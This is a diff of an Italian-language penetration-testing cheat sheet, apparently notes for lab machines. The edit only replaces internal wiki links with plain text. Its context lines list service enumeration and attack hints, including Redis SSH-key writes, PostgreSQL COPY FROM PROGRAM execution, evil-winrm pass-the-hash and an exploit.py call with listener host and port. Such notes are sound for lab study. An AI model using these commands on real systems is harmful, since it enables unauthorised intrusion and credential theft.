@@ -135,9 +135,9 @@ sudo nmap -sU --top-ports 20 -Pn -oN scans/udp.nmap $IP
 > | **5432 PostgreSQL** | `psql -h $IP -U postgres -W` | Dump tabelle, esecuzione comandi via `COPY ... FROM PROGRAM` |
 > | **5985/5986 WinRM** | `evil-winrm -i $IP -u $USER -p $PASS` | Shell remota interattiva con credenziali o Pass-The-Hash |
 > | **6379 Redis** | `redis-cli -h $IP ping` · `redis-cli -h $IP info` | Test no-auth → scrittura chiave SSH in `/root/.ssh/authorized_keys` o cronjob |
-> | **6443 K8s API** | `curl -sk https://$IP:6443/version` · [[Kubernetes_HTB]] | Kubernetes/K3s API Server → test permessi anonimi o token ServiceAccount |
+> | **6443 K8s API** | `curl -sk https://$IP:6443/version` | Kubernetes/K3s API Server → test permessi anonimi o token ServiceAccount |
 > | **8086 InfluxDB** | `curl -i -XPOST "http://$IP:8086/query" --data-urlencode "q=SHOW DATABASES"` | REST API senza auth → dump misurazioni e credenziali |
-> | **10250 Kubelet** | `curl -sk https://$IP:10250/pods` · [[Kubernetes_HTB]] | Kubelet API → dump pod o command execution se `--anonymous-auth` attivo |
+> | **10250 Kubelet** | `curl -sk https://$IP:10250/pods` | Kubelet API → dump pod o command execution se `--anonymous-auth` attivo |
 > | **9000 PHP-FPM / Portainer**| `cgi-fcgi -bind -connect $IP:9000` | FastCGI exploitation per RCE arbitrario su PHP |
 > | **9200/9300 Elastic** | `curl -s http://$IP:9200/_cat/indices?v` · `curl -s http://$IP:9200/_search?q=*` | Dump di indici, credenziali e log memorizzati |
 > | **9229 Node Inspector**| Connessione Chrome DevTools (`chrome://inspect`) | Remote Debugging protocol → esecuzione codice JS come processo owner |
@@ -235,7 +235,7 @@ mysql -h $IP -u $USER -p$PASS -e "SELECT table_schema, table_name, column_name F
 
 > [!important] 🌐 Manuale Completo Web Exploitation (Oracolo Dedicato)
 > La guida esaustiva e dettagliata a tutti i vettori di attacco web (**SQLi, Command Injection, SSTI, File Upload, LFI/RFI, SSRF, CSRF, XSS Bot Exploitation, XXE, Insecure Deserialization, JWT Bypasses, Prototype Pollution, GraphQL & MCP**) è centralizzata nel manuale dedicato:
-> 🔗 **[[Web_exploiting|🌐 Web Application Penetration Testing — Oracolo Operativo]]**
+> 🔗 **🌐 Web Application Penetration Testing — Oracolo Operativo (sezione 11)**
 
 Il flusso sequenziale per la ricognizione rapida del servizio web sul bersaglio:
 
@@ -385,7 +385,7 @@ python3 exploit.py --target http://$DOMAIN --lhost $TUN0 --lport $LPORT
 > 2. **Il fuzzing non trova nulla?** Cambia wordlist (passa da `raft` a `directory-list-2.3-medium.txt`) e testa estensioni non convenzionali (`.action`, `.do`, `.json`, `.api`).
 > 3. **Hai trovato un vhost ma punta alla stessa pagina?** Cerca cartelle `/api/`, `/admin/`, `/v1/`, console Swagger o documentazione GraphQL (`/graphql`).
 > 4. **Hai trovato credenziali ma nessun login web?** Prova le credenziali su SSH (porta 22), FTP (porta 21), SMB o database esposti.
-> 5. **Approfondimenti su vettori complessi?** Consulta l'oracolo: **[[Web_exploiting|🌐 Web Exploiting Master Playbook]]**.
+> 5. **Approfondimenti su vettori complessi?** Consulta l'oracolo: **🌐 Web Exploiting Master Playbook (sezione 11)**.
 
 ---
 
